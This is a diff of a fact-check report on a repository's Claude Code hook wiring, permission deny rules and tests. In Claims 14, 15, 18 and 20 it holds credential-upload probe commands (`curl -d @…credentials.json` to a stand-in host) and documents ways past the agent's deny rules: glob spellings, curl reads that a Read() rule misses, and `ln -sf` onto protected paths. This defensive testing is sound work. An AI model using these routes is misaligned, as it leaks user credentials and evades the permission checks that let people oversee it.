+Commands: `bash G/dbg.sh` (cwd `G/pp/h`, 2026-12-24T22:00:59Z), `bash G/probes.sh` (cwd `G`, finished 2026-12-24T21:59:04Z); each exit 0.
 
----
-
-## Claim 13: "Failure-pattern grep: FP-016, FP-161, FP-214"; "To run `rerun.sh.txt` again, give it a checkout of 105c7dc8 and the harness from the 2026-12-15 re-test's appendices, extracted into `h/` and `c/` beside it"
-
-**Location:** `docs/working/research-2026-12-24-retire-auto-approve-hook.md:76-85`
-**Type:** Behavioral / Reference
-**Verdict:** Verified
-**Confidence:** High
-**Verification mode:** executed
-**Scope:** Covers the re-run recipe, which I followed; does not mention that `hooked.py.txt` and `pairs.py.txt` must lose their `.txt` ending first, because the script calls `$B/hooked.py` and `$B/pairs.py`.
-**Legibility-target:** for-orchestrator-synthesis
-
-The recipe reproduced the committed output (Claim 6). FP-161 is quoted in Claim 3.
-
-**Evidence:** `runs/retire-auto-approve-hook-2026-12-24/rerun.sh.txt:1-35`, `S/rerun-mine.txt`
+**Evidence:** `G/logs/dbg.txt`, `G/logs/probes.txt`
 
 ---
 
-## Claim 14: "Size: about 170 changed code lines, plus the 1,832 deleted with the two files."
+## Claim 14: "The `Read(...)` rule stops only some shell reads (`cat`, not `curl -d @FILE`). Claude Code applies the deny even after a hook `allow` (host test Q-082) … a spelling without the literal name … gets past it"
 
-**Location:** `docs/working/research-2026-12-24-retire-auto-approve-hook.md:89`
-**Type:** Configuration
-**Verdict:** Mostly accurate
-**Confidence:** High
-**Verification mode:** executed
-**Scope:** Covers the count by the size gate's own command; does not judge the cap or the waiver.
-**Legibility-target:** for-author
-
-The command in `workflows/pr-prep.md:88-92` prints 2024 at HEAD, so 192 lines besides the 1,832. It printed 2008 at 71f3b57f, so 176. "About 170" was near at the first commit; "about 190" is right now. The conclusion, far over the 400-line cap, does not change. Command as printed in that file, cwd the worktree, exit 0, about 21:39 UTC; the two numbers are its whole output.
-
-**Evidence:** `workflows/pr-prep.md:88-92`, `S/mut.out.txt`
-
----
-
-## Claim 15: "`0` means the entry is gone. Before the release the same command prints `1`."
-
-**Location:** `docs/working/research-2026-12-24-retire-auto-approve-hook.md:102-111`
+**Location:** `guides/bare-host-hook-wiring.md:212-216`
 **Type:** Behavioral
 **Verdict:** Verified
 **Confidence:** High
 **Verification mode:** executed
-**Scope:** Covers this container's settings today and merged settings of the new wiring; does not cover a settings file that holds a hook without a `command` (such as a prompt hook) or no hooks at all, where the command prints an error and no number.
 **Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers stand-in files and rules of the same shape on 2.1.358; does not touch the real login file, and does not list every read that `Read()` misses.
 
-Run in this container it printed `1` (exit 0, about 21:35 UTC). On the old wiring's merge it printed 1, and 0 after the new merge (R3). On a hook with no `command`, R3 shows `null (null) and string ("auto-approve") cannot have their containment checked`, exit 5. The `UNWIRE hook:` line is Claim 17.
+With `curl` and `cat` allowed and `Read(private.txt)` denied: `cat private.txt` DENIED, `curl -d @private.txt https://example.invalid` RAN. With `Bash(*.qcred-canary*)` denied under a hook that always allows: `curl -d @$HOME/x/.qcred-canary …` DENIED, `cat ~/x/.q*` RAN. Q-082 is at `docs/working/questions-archive.md:2042`.
 
-**Evidence:** `docs/working/research-2026-12-24-retire-auto-approve-hook.md:104-111`, `S/merge.out.txt`
+Commands: `bash G/probes.sh`, `bash G/last.sh`; cwd `G`; each exit 0; 2026-12-24T21:59:04Z and 22:00:49Z.
+
+**Evidence:** `G/logs/probes.txt`, `G/logs/last.txt`
 
 ---
 
-## Claim 16: "An old entry can stay if the merge did not run, if it shares a group with a hook of your own, or if it names another config dir or spells the path differently … with an old copy of the file still there it goes on approving."
-
-**Location:** `guides/bare-host-hook-wiring.md:225-229`
-**Type:** Behavioral
-**Verdict:** Verified
-**Confidence:** High
-**Verification mode:** executed
-**Scope:** Covers each listed reason and the old copy's answer where `shfmt` is installed; an old copy with no `shfmt` approves nothing (Claim 12).
-**Legibility-target:** for-orchestrator-synthesis
-
-R3, entries before and after two merges: own config dir 1 to 0; group shared with a user's hook 1 to 1; another config dir 1 to 1; `$HOME/…` 1 to 1; `~/…` 1 to 1. The rule is `all((.command // "") | contains($dir + "/hooks/"))` (`hooks/lib/wiring-merge.jq:43-44`). A skipped merge leaves the file as it was (bats case 6, passing).
-
-**Evidence:** `hooks/lib/wiring-merge.jq:38-47`, `devcontainer-config/link-claude-home.sh:91-124`, `S/merge.out.txt`, `S/noshfmt.out.txt`
-
----
-
-## Claim 17: "`install.sh` unwires it (its review shows an `UNWIRE hook:` line)."
-
-**Location:** `guides/bare-host-hook-wiring.md:225`
-**Type:** Behavioral
-**Verdict:** Verified
-**Confidence:** High
-**Verification mode:** executed
-**Scope:** Covers the review program's output for the old and new merged settings, taken from `install.sh` and run alone; does not establish a whole `install.sh` run with this entry.
-**Legibility-target:** for-orchestrator-synthesis
-
-The program at `devcontainer-config/install.sh:1071-1090`, run on the two merges, prints one line: `UNWIRE hook: "PreToolUse [Bash] bash /home/u/.claude/hooks/auto-approve-allowed-commands.sh"`.
-
-**Evidence:** `devcontainer-config/install.sh:1067-1091`, `S/merge.out.txt`
-
----
-
-## Claim 18: "the shell backstop for the credentials file is the `Bash(*.credentials.json*)` deny rule. The `Read(...)` rule stops only some shell reads (`cat`, not `curl -d @FILE`). Claude Code applies the deny even after a hook `allow` … a spelling without the literal name … gets past it."
-
-**Location:** `guides/bare-host-hook-wiring.md:212-216`; same claims at `hooks/wiring.json:46-51` and `test/link-claude-home-wiring.bats:305-307`
-**Type:** Behavioral
-**Verdict:** Verified
-**Confidence:** High
-**Verification mode:** executed
-**Scope:** Covers 2.1.358, headless, with allow rules for the commands used; does not establish `auto` mode, or every program a `Read()` rule may or may not cover.
-**Legibility-target:** for-orchestrator-synthesis
-
-With only a `Read()` deny on a file, `cat` and `head` were DENIED and `curl -d @$HOME/…` RAN (R4). With the shipped permission rules merged by the shipped merge program, `curl -d @$HOME/.claude/.credentials.json …` was DENIED, also under a hook that always says allow, and the glob `.c*` RAN (R5).
-
-**Evidence:** `hooks/wiring.json:46-51`, `S/pp.out.txt`, `S/pp2.out.txt`
-
----
-
-## Claim 19: "where an allow rule covers `ln`, `ln -sf` onto a denied path runs (Claude Code 2.1.354), and the guard does not catch it."
+## Claim 15: "where an allow rule covers `ln`, `ln -sf` onto a denied path runs (Claude Code 2.1.354), and the guard does not catch it"
 
 **Location:** `guides/bare-host-hook-wiring.md:217-218`
 **Type:** Behavioral
 **Verdict:** Verified
 **Confidence:** High
 **Verification mode:** executed
-**Scope:** Covers `ln -sf` onto an `Edit`-denied path with the allow rule, on 2.1.354 (stored) and 2.1.358 (run), and the guard's silence on the protected settings and hooks paths; other uncaught writers are not listed there.
 **Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers `~` and `$HOME` spellings of the target; does not cover `${HOME}` or other variables, which asked in the stored verdicts.
 
-The stored verdict is `p9-nohook	RAN	-	'ln -sf a.txt ~/.qpp/target.json'`, and R4 gives RAN too. The guard answered nothing for `ln -sf` onto the settings and hooks paths, in a marked session or not, and `deny` for `install`, `cp` and `>` on the same path (R8).
+The stored 2.1.354 rows have `ln -sf a.txt ~/.qpp/target.json` RAN with no hook, and it ran again on 2.1.358 while the `cp` control was DENIED. Fed `ln -sf` commands onto the config dir's settings and instruction file, HEAD's guard prints nothing; the `cp` control prints `"permissionDecision": "deny"`.
 
-**Evidence:** `runs/probe-rerun-2-1-354-2026-12-22/expected/retest-verdicts.tsv:148`, `S/pp.out.txt`, `S/guard.out.txt`
+Commands: `bash G/probes.sh` (cwd `G`), `bash G/mutants.sh` (cwd `G/new`); each exit 0; 2026-12-24T21:59:04Z and 21:57Z.
+
+**Evidence:** `runs/probe-rerun-2-1-354-2026-12-22/expected/retest-verdicts.tsv`; `G/logs/probes.txt`, `G/logs/mutants.txt`
 
 ---
 
-## Claim 20: "In other modes some commands it approved ask again although your rules allow every part, such as `cd DIR && git log`, or `ls /tmp` and `cd /tmp; ls` (a path outside the project)."
+## Claim 16: "Claude Code now matches piped and compound commands against your allow rules itself … In other modes some commands it approved ask again although your rules allow every part, such as `cd DIR && git log`, or `ls /tmp` and `cd /tmp; ls` (a path outside the project)"
 
 **Location:** `guides/bare-host-hook-wiring.md:219-224`
 **Type:** Behavioral
 **Verdict:** Verified
 **Confidence:** High
 **Verification mode:** executed
-**Scope:** Covers the three examples in default mode on 2.1.358, and piped and `&&` lists of allowed parts running natively; the examples are not a full list, and a plain `cd sub && ls` inside the project also asks (Claim 8b).
 **Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers the three examples and simple pipes and `&&` lists in default mode on 2.1.358; does not test `acceptEdits` or `plan` mode, and the 8 commands in `auto` mode rest on the cited research.
 
-With `cd`, `ls` and `git` allowed, all three were PROMPTED without the hook and RAN with it (R4). `ls | head -3 && git status` RAN without it. The "all 8 commands" half is Claim 5.
+Without the hook, `ls | cat` and `ls && ls -la` ran, and `ls /tmp`, `cd /tmp; ls`, `cd sub && git log`, `cd ./sub && git log` and `cd /tmp && git log` asked. With the hook all of them ran. The examples do not depend on a deny rule, unlike the one in Claim 7.
 
-**Evidence:** `S/pp.out.txt`
+Command: `bash G/probes.sh`; cwd `G`; exit 0; finished 2026-12-24T21:59:04Z.
+
+**Evidence:** `G/logs/probes.txt`, `G/logs/cdprobe2.txt`
 
 ---
 
-## Claim 21: "The next image build redoes every layer below the removed one. It is slower once, and it installs that day's Claude Code even though `CLAUDE_CODE_REFRESH` did not move, so a failure of the mod check there need not come from this change."
+## Claim 17: "a group that runs only files under the config dir's hooks/ is replaced, so an edited or removed hook leaves an already-merged settings.json at the next run. Permission rules are matched by their text, so one edited or removed below stays there until pruned by hand"
 
-**Location:** `docs/working/research-2026-12-24-retire-auto-approve-hook.md:115`
-**Type:** Behavioral
-**Verdict:** Unverifiable
-**Confidence:** Medium
-**Verification mode:** static
-**Scope:** Covers the static order of the layers, which supports the claim; does not establish it: execution is required and this sandbox has no Docker.
-**Legibility-target:** for-orchestrator-synthesis
-
-The install, `RUN : "$CLAUDE_CODE_REFRESH" && npm install -g @anthropic-ai/claude-code@${CLAUDE_CODE_VERSION}` (`:380`), sits below the cut (`:144`), with `ARG CLAUDE_CODE_VERSION=latest` (`:19`). This diff does not touch `ARG CLAUDE_CODE_REFRESH=2026-12-22` (`:379`). The mod check runs in the build at `:524` and `:531`. The file says "Docker reuses this layer until something above it changes" (`:373`).
-
-**Evidence:** `devcontainer-config/Dockerfile:19`, `devcontainer-config/Dockerfile:371-380`, `devcontainer-config/Dockerfile:524-531`
-
----
-
-## Claim 22: The other "For the dev cycle" items: Q-098 can close; Q-492 asks for two trust probes; three roadmap ideas build on the hook; row 53 is printed each cycle; which files still state #39344 as fact
-
-**Location:** `docs/working/research-2026-12-24-retire-auto-approve-hook.md:114-118`
-**Type:** Reference
-**Verdict:** Verified
-**Confidence:** High
-**Verification mode:** static
-**Scope:** Covers each pointer and the files named; the list of #39344 texts leaves out decision 023's amendment B and log row 53, which are records.
-**Legibility-target:** for-orchestrator-synthesis
-
-- `docs/roadmap.md:52`: "When it merges, watch Q-098 (a global allow list) closes."
-- `docs/working/watching.md:351`: "when this fires, also re-run `trust-matrix.sh.txt` and `live-check.sh.txt`".
-- The ideas are at `docs/roadmap.md:115`, `:357` and `:361`.
-- The digest prints every log row that matches `Revisit[^|]*` (`scripts/dev-cycle.sh:394`), and row 53 still holds "Revisit if the hook is ever relied on".
-- #39344 as fact: `hooks/guard-trusted-writes.py:16-18`, `:561` and `:757`; `test/hooks/guard-trusted-writes.bats:16` and `:1385`; `test/link-claude-home-wiring.bats:282`. The guide says "reported" (`guides/bare-host-hook-wiring.md:93`).
-
-**Evidence:** `docs/roadmap.md:52`, `docs/working/watching.md:351`, `scripts/dev-cycle.sh:380-396`
-
----
-
-## Claim 23: "for each event below, a group that runs only files under the config dir's hooks/ is replaced … Permission rules are matched by their text, so one edited or removed below stays there until pruned by hand." and "Every hook here is non-blocking EXCEPT guard-trusted-writes.py … and live-verify-gate.sh"
-
-**Location:** `hooks/wiring.json:25-37`
+**Location:** `hooks/wiring.json:25-30`
 **Type:** Behavioral
 **Verdict:** Verified
 **Confidence:** High
 **Verification mode:** executed
-**Scope:** Covers the merge for hook groups and permission rules, and which wired hooks can stop a call; the two old spellings the merge does prune are left to the program's header, as the text says.
 **Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers groups under an event the wiring still has ("for each event below") and rules the wiring no longer carries; does not cover an event dropped from the wiring, whose groups stay, or the two legacy rule forms the program prunes itself, which its header describes.
 
-R3: a rule of ours that the wiring no longer has is kept, and a group of ours under an event the wiring no longer has is kept, which "for each event below" allows for. Idempotence is bats case 2, passing. Of the six other hooks only `claude-config-audit.sh` has an `exit 2` (`:121`), and it is wired to `PostToolUse`, after the edit has run.
+The idempotence case, the stale-group case and the retirement case pass at HEAD (18 of 18 in the file). For rules the program subtracts the current list only: `(((.permissions[$mode] // []) - $wiring.permissions[$mode]` (`hooks/lib/wiring-merge.jq:60`, excerpt; the enclosing reduce continues to the end of the file — read).
 
-**Evidence:** `hooks/lib/wiring-merge.jq:38-69`, `hooks/claude-config-audit.sh:121`, `S/merge.out.txt`, `S/mut.out.txt`
+Command: `bash G/mutants.sh`; cwd `G/new`; exit 0; 2026-12-24T21:55:53Z.
+
+**Evidence:** `hooks/lib/wiring-merge.jq:32-69`; `G/logs/mutants.txt`
 
 ---
 
-## Claim 24: "Claude Code issue #39344 reported that a hook 'ask' overrides permissions.deny (it did not in headless runs on 2.1.347 to 2.1.354, but the guard still defers)."
+## Claim 18: "Every hook here is non-blocking EXCEPT guard-trusted-writes.py … and live-verify-gate.sh"
 
-**Location:** `hooks/wiring.json:39-45`
-**Type:** Reference
+**Location:** `hooks/wiring.json:32-37`
+**Type:** Behavioral
 **Verdict:** Verified
 **Confidence:** High
 **Verification mode:** static
-**Scope:** Covers the three versions tested (2.1.347, 2.1.348, 2.1.354) and the guard's deferral; versions between them, the interactive screen and the issue's own text were not checked.
 **Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers whether a hook can stop a tool call or prompt; does not mean the others never exit 2: `claude-config-audit.sh` does, after the edit has happened.
 
-The stored 2.1.354 verdicts read `p1-ask-deny	DENIED	ask	'cat x.qpp-canary'`; the 2.1.347 research says "a hook `ask` does not override a deny rule", and the 2.1.348 re-run says the same of an `Edit` deny. The guard's comment is "DO NOT "ask": that would override your permissions.deny (#39344)" (`hooks/guard-trusted-writes.py:757`).
+The gate ends in `exit 2` (`hooks/live-verify-gate.sh:253`) and the guard emits `"deny"`. The auditor is `PostToolUse` and says "The edit itself has already happened; nothing is blocked" (`hooks/claude-config-audit.sh:16`). The two reminders and two usage loggers end in `exit 0`, and `web-taint-mark.py` in `sys.exit(0)`. Decision 023 names the opt-out: "**`CC_SKIP_HOOK_WIRING=1`** skips the merge entirely." (`docs/decisions/023-wire-hooks-from-the-image.md:45`).
 
-**Evidence:** `runs/probe-rerun-2-1-354-2026-12-22/expected/retest-verdicts.tsv:6`, `docs/working/research-2026-12-15-permission-premises-retest.md:110`, `docs/working/research-2026-12-15-probe-rerun-2-1-348.md:14`
+**Evidence:** `hooks/live-verify-gate.sh:253`, `hooks/claude-config-audit.sh:121`, `hooks/log-usage.sh:91`, `hooks/log-usage-post.sh:72`, `hooks/dd-routing-reminder.sh:56`, `hooks/batch-feedback-routing-reminder.sh:98`
 
 ---
 
-## Claim 25: The new and changed cases in `test/link-claude-home-wiring.bats` check what their names and comments say
+## Claim 19: "Claude Code issue #39344 reported that a hook 'ask' overrides permissions.deny (it did not in headless runs on 2.1.347 to 2.1.354, but the guard still defers)"
 
-**Location:** `test/link-claude-home-wiring.bats:185-243`, `test/link-claude-home-wiring.bats:304-314`
+**Location:** `hooks/wiring.json:39-44`
+**Type:** Behavioral / Reference
+**Verdict:** Verified
+**Confidence:** High
+**Verification mode:** executed
+**Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers headless runs on the three versions measured in that range (2.1.347, 2.1.348, 2.1.354) and 2.1.358; does not cover the versions between them, the interactive screen, or the issue's text, which was not fetched.
+
+The first re-test says "**Obsolete in a headless run.** Deny wins for Bash (project and user tier) and for the Write and Edit tools" (`docs/working/research-2026-12-15-permission-premises-retest.md:15`), and the stored 2.1.354 rows `p1-ask-deny`, `p1-ask-deny-user` and `p4d-ask-deny` are DENIED. My run of `p1-ask-deny` on 2.1.358: `DENIED    hook=ask`. The guard still defers on that tier (`hooks/guard-trusted-writes.py:755-759`).
+
+Command: `bash G/probes.sh`; cwd `G`; exit 0; finished 2026-12-24T21:59:04Z.
+
+**Evidence:** `G/logs/probes.txt`; `runs/probe-rerun-2-1-354-2026-12-22/expected/retest-verdicts.tsv`
+
+---
+
+## Claim 20: "A Read() rule is not made to cover every shell read of the file … this rule refuses any command that names it, such as `curl -d @$HOME/.claude/.credentials.json`. It holds even when a hook says allow … a spelling without the literal name … gets past it"
+
+**Location:** `hooks/wiring.json:46-51`
 **Type:** Behavioral
 **Verdict:** Verified
 **Confidence:** High
 **Verification mode:** executed
-**Scope:** Covers the three cases against the mutations below; does not establish `install.sh`'s use of the same program (`test/install-host.bats`).
-**Legibility-target:** for-automated-gate
+**Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers a stand-in rule and file of the same shape; does not cover quoted or backslashed spellings of the name, which do not hold the literal text either.
 
-All 18 cases pass at HEAD. Under mutation (R2):
+Same probes as Claim 14: the `curl -d @$HOME/…` form was DENIED under an always-allow hook, and the glob form ran.
 
-| Mutation | Cases that fail |
-|---|---|
-| The old `hooks/wiring.json` | 7 (missing hook) and 10 (retired hook) |
-| Deep-equality subtraction | 9 (stale group) and 10 |
-| The merge drops the user's groups | 3, 10 and 11 |
-| The gate leaves the wiring | 10 |
-| The credentials rule leaves the wiring | 15 |
-| `UserPromptSubmit` holds one hook | 9, at its "Not vacuous" check |
-| The hook's file is back | 10 |
+Command: `bash G/last.sh`; cwd `G`; exit 0; 2026-12-24T22:00:49Z.
 
-This also confirms the research doc's line 98, that the old wiring fails the first case and the "every wired hook exists" case.
-
-**Evidence:** `test/link-claude-home-wiring.bats:185-243`, `S/mut.out.txt`
+**Evidence:** `G/logs/last.txt`, `hooks/wiring.json:134`
 
 ---
 
-## Claim 26: Commit messages: "0 of 223 calls that start running and 16 that ask again" (71f3b57f); "Size: about 2,010 code lines against main, 1,832 of them the two deleted files" (5e026a41)
+## Claim 21: The new and changed test cases check what their names and comments say
 
-**Location:** commits 71f3b57f and 5e026a41
-**Type:** Reference
+**Location:** `test/link-claude-home-wiring.bats:185-243`, `test/link-claude-home-wiring.bats:304-313`
+**Type:** Behavioral
+**Verdict:** Verified
+**Confidence:** High
+**Verification mode:** executed
+**Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers the stale-group, retirement and credentials cases against seven mutants; does not establish that a group mixing our hook with a user's is kept: with `all()` changed to `any()` in the merge, all 18 tests still pass, and no changed case claims to test that.
+
+| Mutant | Test 9 (stale group) | Test 10 (retirement) | Test 15 (credentials) |
+|---|---|---|---|
+| None | ok | ok | ok |
+| Deep-equality merge | fails | fails | ok |
+| Merge drops the user's groups too | ok | fails | ok |
+| 105c7dc8's `wiring.json`, hook file absent | ok | fails | ok |
+| `UserPromptSubmit` cut to one hook | fails (its vacuity guard) | ok | ok |
+| Gate unwired | ok | fails | ok |
+| Credentials rule removed | ok | ok | fails |
+| `any()` for `all()` | ok | ok | ok |
+
+The fixture's Bash group has the same two commands in the same order as the last wiring that carried the hook, by the branch's own diff of `hooks/wiring.json`.
+
+Command: `bash G/mutants.sh` (each run is `timeout 200 bats test/link-claude-home-wiring.bats`); cwd `G/new`; exit 0; 2026-12-24T21:55:53Z to 21:57:43Z.
+
+**Evidence:** `test/link-claude-home-wiring.bats:213`: "@test \"the retired auto-approve hook leaves already-merged settings; the user's own Bash hook stays (Q-475)\" {"; `G/logs/mutants.txt`
+
+---
+
+## Claim 22: Commit messages of 71f3b57f, 5e026a41 and ba461461
+
+**Location:** commits 71f3b57f, 5e026a41, ba461461
+**Type:** Reference / Behavioral
 **Verdict:** Mostly accurate
 **Confidence:** High
 **Verification mode:** executed
-**Scope:** Covers the figures in both messages and what 5e026a41 says it changed; does not check the rubric or override-log rows it names.
-**Legibility-target:** for-author
+**Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers their statements about code, tests, corpus and size; does not check what they say of the review passes' findings and dispositions.
 
-71f3b57f is right throughout (Claims 5, 6 and 25; Q-475's option [1] does read "about 1,800 lines" and "Reading one merge entry", with no "waiver"). The imprecise part is 5e026a41's size: the gate's command prints 2024 at that commit, not about 2,010. 2008 was the count one commit earlier. Nothing follows from the difference. The rest of 5e026a41 matches its diff.
+One figure is imprecise and already known: 5e026a41 says "about 2,010 code lines against main"; the count at that commit is 2,024 (2,008 at 71f3b57f). It cannot be edited. The rest holds: 0 of 223 start running and 16 ask again (Claim 6); 1,832 deleted lines; ba461461's 2,024. ba461461's two repairs are real: the earlier check command fails with jq exit 5 on a hook with no command, and 5e026a41's version of the retirement test fails under a `TMPDIR` named `retire-auto-approve-hook`, where HEAD's passes.
 
-**Evidence:** `workflows/pr-prep.md:88-92`, `S/mut.out.txt`, `S/rerun-mine.txt`
+Command: `bash G/more.sh`; cwd `/tmp`, then `G/p1` and `G/new` for the bats runs; exit 0; 2026-12-24T21:58:44Z.
+
+**Evidence:** `G/logs/more.txt`; `git diff --numstat main...COMMIT -- . ':!docs' ':!runs'`
 
 ---
 
-## Completeness search
+## Claim 23: No live text, test or script still describes the hook, or a count of hooks, as present
 
-No other live text, test or script describes the hook as present (paraphrased — no quote available because this covers absence of matches). A case-insensitive search for `auto-approv` outside records gives the guard's general comment, the new wiring test, the guide's last bullet, decision 023, the decision log, and `docs/roadmap.md`, which the brief puts out of scope. Counts of eight or nine hooks remain only in decisions 022 and 023 and log row 23, which are records.
+**Location:** `README.md:157-163`, `guides/bare-host-hook-wiring.md:190`
+**Type:** Staleness
+**Verdict:** Verified
+**Confidence:** High
+**Verification mode:** static
+**Legibility-target:** for-orchestrator-synthesis
+**Scope:** Covers every tracked file outside the records the brief leaves alone; does not cover `docs/roadmap.md` (`:47`, `:110`, `:348`, `:352`, `:356` still speak of the hook), which the brief leaves to the dev cycle.
+
+A case-insensitive search for `auto-approve`, `auto_approve` and `shfmt` leaves the guide's removal note, the retirement test, one general comment in the guard that stays true, dated decision records and the roadmap (paraphrased — no quote available because the claim covers absence of matches). Counts of hooks appear only in dated decision records: 023's "eight", log row 23's "nine", and 022's note of 2026-07-30, "and wires all nine hooks by merge at container start" (`docs/decisions/022-claude-workflows-payload-in-cc-isolated.md:75`). The wiring now holds eight.
+
+**Evidence:** `guides/bare-host-hook-wiring.md:190`: "The hook test suites cover the same ground offline: `bats test/hooks/`."; `hooks/guard-trusted-writes.py:719`
+
+---
 
 ## Claims Requiring Attention
 
 ### Incorrect
-- **Claim 8b** (`docs/working/research-2026-12-24-retire-auto-approve-hook.md:38`, `:44`): it is not the write that makes `cd sub && mv a b` ask. A plain `cd sub && ls` asks too, and `cd ./sub && mv a b` runs. Say "a folder change by plain name, whatever follows it, and any folder change before `git`".
+None.
+
+### Stale
+None.
 
 ### Mostly Accurate
-- **Claim 8a** (`docs/working/research-2026-12-24-retire-auto-approve-hook.md:38`): `ls /tmp` is not one of the 16 "alone", only as the second line of `ls -la` / `ls /tmp`.
-- **Claim 14** (`docs/working/research-2026-12-24-retire-auto-approve-hook.md:89`): "about 170 changed code lines" is 192 at HEAD.
-- **Claim 26** (commit 5e026a41): "about 2,010 code lines" is 2,024 at that commit.
+- **Claim 7** (`docs/working/research-2026-12-24-retire-auto-approve-hook.md:38`): `cd sub && ls` asks only when a `Read(...)` deny rule is also in force (as `hooks/wiring.json` ships); with allow rules alone it runs. Add that condition.
+- **Claim 22** (commit 5e026a41): "about 2,010" code lines is 2,024. Known; the message cannot be edited.
 
 ### Unverifiable
-- **Claim 21** (`docs/working/research-2026-12-24-retire-auto-approve-hook.md:115`): needs a Docker build; the file's layer order supports it.
+None.
 
 ## Goal-Alignment Note
 
-- **Success criterion:** A report saved at the report path below, structured per the code-fact-check skill.
-- **Answered:** all seven items of the shared brief and both commit messages, most by execution on Claude Code 2.1.358.
-- **Out of scope:** the write guard's behaviour, old records, the review reports under `docs/reviews/`, and the interactive screen.
-- **Escalate:** nothing blocks. Claim 8b is a wrong sentence in a research doc; it understates which commands ask again and hides no loosened check.
+- **Success criterion:** "A report saved at the report path below, structured per the code-fact-check skill."
+- **Answered:** all seven listed claim groups and the three commit messages. The corpus was re-run in full, the stored verdicts recounted, the tests run against seven mutants, and the guide's behaviour claims probed live on 2.1.358.
+- **Out of scope:** the image build, the interactive screen, `auto` mode (needs a live model), the transcript counts behind "8 of 65,154", and the review reports.
+- **Escalate:** nothing blocks. The one new point is the missing condition in Claim 7, in a working document.
